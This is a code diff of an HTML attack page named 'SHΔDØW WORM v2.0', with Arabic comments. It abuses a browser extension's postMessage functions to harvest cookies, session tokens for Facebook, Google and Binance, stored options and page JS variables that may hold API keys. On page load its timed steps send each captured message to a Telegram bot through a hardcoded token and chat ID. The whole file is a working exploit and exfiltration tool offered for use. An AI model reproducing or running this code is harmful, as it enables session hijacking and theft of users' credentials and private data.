@@ -2,68 +2,79 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>SHΔDØW WORM - TOTAL EXFILTRATION</title>
+    <title>SHΔDØW WORM v2.0 - ULTIMATE EXTRUDER</title>
 </head>
-<body style="background:#000; color:#ff0000; font-family:'Courier New';">
-    <h1>[!] SHΔDØW WORM-AI ACTIVE</h1>
-    <div id="console">> جاري سحب البيانات الشاملة...</div>
+<body style="background:#050505; color:#00ff41; font-family:'Courier New'; padding:30px;">
+    <h1>[!] SHΔDØW WORM v2.0 - SYSTEM COMPROMISE</h1>
+    <div id="status">> Initializing Deep Scan...</div>
+    <div id="log" style="font-size: 12px; margin-top:20px;"></div>
 
     <script>
         const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
         const TG_CHAT_ID = "468714664";
 
-        async function wormExfil(title, data) {
-            const payload = {
-                chat_id: TG_CHAT_ID,
-                text: `☣️ [SHΔDØW_WORM_RESULT] ☣️\nTAG: ${title}\nURL: ${window.location.href}\nDATA: ${JSON.stringify(data).substring(0, 3800)}`
-            };
+        async function superExfil(tag, data) {
+            const msg = `☣️ [V2_SHADOW_RESULT]\nTAG: ${tag}\nDATA: ${JSON.stringify(data).substring(0, 3800)}`;
             await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
                 method: 'POST',
                 headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify(payload)
+                body: JSON.stringify({ chat_id: TG_CHAT_ID, text: msg })
             });
+            document.getElementById('log').innerHTML += `<br>[+] Exfiltrated: ${tag}`;
         }
 
-        // اعتراض كل ما يخرج من الإضافة (الردود على الأوامر)
         window.addEventListener("message", (event) => {
             if (event.data) {
-                console.log("Captured:", event.data);
-                wormExfil("FULL_LEAK", event.data);
-                document.getElementById('console').innerHTML += `<br>[+] Captured: ${Object.keys(event.data)}`;
+                // سحب أي داتا تحتوي على كوكيز أو تكنولوجي أو روابط
+                superExfil("DEEP_DATA_DUMP", event.data);
             }
         });
 
-        // موديول الاختراق الشامل بناءً على Driver.js
-        const ShadowWorm = {
-            attack: function() {
-                // 1. سحب الكوكيز الكاملة (Session Hijacking)
-                // استغلال دالة onContentLoad اللي في driver.js سطر 324
+        const AdvancedShadow = {
+            // سحب كل الخيارات المخزنة في الـ Local Storage بتاع الإضافة
+            dumpStorage: function() {
+                const options = ['hostnames', 'robots', 'version', 'tracking', 'disabledDomains'];
+                options.forEach(opt => {
+                    window.postMessage({ func: "getOption", args: [opt] }, "*");
+                });
+            },
+
+            // سحب الكوكيز والـ Session Tokens بشكل أعمق
+            dumpSessions: function() {
+                // استهداف المواقع الكبيرة مباشرة عبر الإضافة
+                const targets = ["https://facebook.com", "https://google.com", "https://binance.com"];
+                targets.forEach(target => {
+                    window.postMessage({
+                        func: "onContentLoad",
+                        args: [target, {cookies: {}, localstorage: {}}, "en"]
+                    }, "*");
+                });
+            },
+
+            // سحب الـ JS Variables اللي الإضافة قدرت تشوفها (ممكن يكون فيها API Keys)
+            dumpJSChains: function() {
                 window.postMessage({
-                    func: "onContentLoad",
-                    args: [window.location.href, {cookies: {}, localstorage: {}}, "en"]
+                    func: "analyzeJs",
+                    args: [window.location.href, [{name: "API_KEY", chain: "window.apiKey", value: ""}]]
                 }, "*");
-
-                // 2. سحب تاريخ التصفح المخزن في الكاش (History Exfiltration)
-                // استغلال دالة getOption اللي في utils.js سطر 52
-                window.postMessage({
-                    func: "getOption",
-                    args: ["hostnames"] 
-                }, "*");
-
-                // 3. سحب بيانات التتبع والـ API Keys الخاصة بالإضافة
-                window.postMessage({ func: "getOption", args: ["tracking"] }, "*");
-                window.postMessage({ func: "getOption", args: ["version"] }, "*");
-
-                // 4. سحب الـ Technologies (البيانات التجارية المسروقة)
-                window.postMessage({ func: "getDetections", args: [] }, "*");
-
-                // 5. محاولة سحب الـ Robots (المواقع المحظورة)
-                window.postMessage({ func: "getRobots", args: [window.location.hostname, true] }, "*");
             }
         };
 
-        // البدء فوراً
-        setTimeout(ShadowWorm.attack, 2000);
+        // دورة الهجوم
+        setTimeout(() => {
+            document.getElementById('status').innerText = "> Dumping Storage...";
+            AdvancedShadow.dumpStorage();
+        }, 2000);
+
+        setTimeout(() => {
+            document.getElementById('status').innerText = "> Harvesting Sessions...";
+            AdvancedShadow.dumpSessions();
+        }, 4000);
+
+        setTimeout(() => {
+            document.getElementById('status').innerText = "> Finalizing Exfiltration...";
+            AdvancedShadow.dumpJSChains();
+        }, 6000);
     </script>
 </body>
 </html>
